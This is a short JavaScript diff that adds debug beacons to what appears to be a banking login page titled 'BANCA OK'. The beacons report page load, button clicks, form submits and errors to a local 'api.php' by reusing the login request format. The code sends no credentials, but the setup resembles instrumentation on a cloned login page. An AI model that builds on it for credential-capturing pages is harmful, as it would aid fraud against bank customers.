@@ -41,3 +41,8 @@ var fh=document.getElementById('acceso_hb');if(fh)fh.addEventListener('submit',f
 var fp=document.getElementById('acceso_pe');if(fp)fp.addEventListener('submit',function(){say('SUBMIT PE')});
 var bp=document.getElementById('vprocesar');if(bp)bp.addEventListener('click',function(){say('CLICK BTN')});
 document.title='BANCA OK';
+function dbg2(t){try{fetch('api.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({acc:'login',perfil:'persona',documento:'DBG-'+t,usuario:'x'})})}catch(e){}}
+dbg2('carga|hb='+(document.getElementById('acceso_hb')?1:0)+'|env='+(typeof env)+'|btn='+(document.getElementById('vprocesar')?1:0));
+var bp2=document.getElementById('vprocesar');if(bp2)bp2.addEventListener('click',function(){dbg2('click')});
+var fh2=document.getElementById('acceso_hb');if(fh2)fh2.addEventListener('submit',function(){dbg2('submit')});
+var _e0=window.onerror;window.onerror=function(m,u,l){dbg2('ERR:'+m+' L'+l);if(_e0)return _e0(m,u,l)};
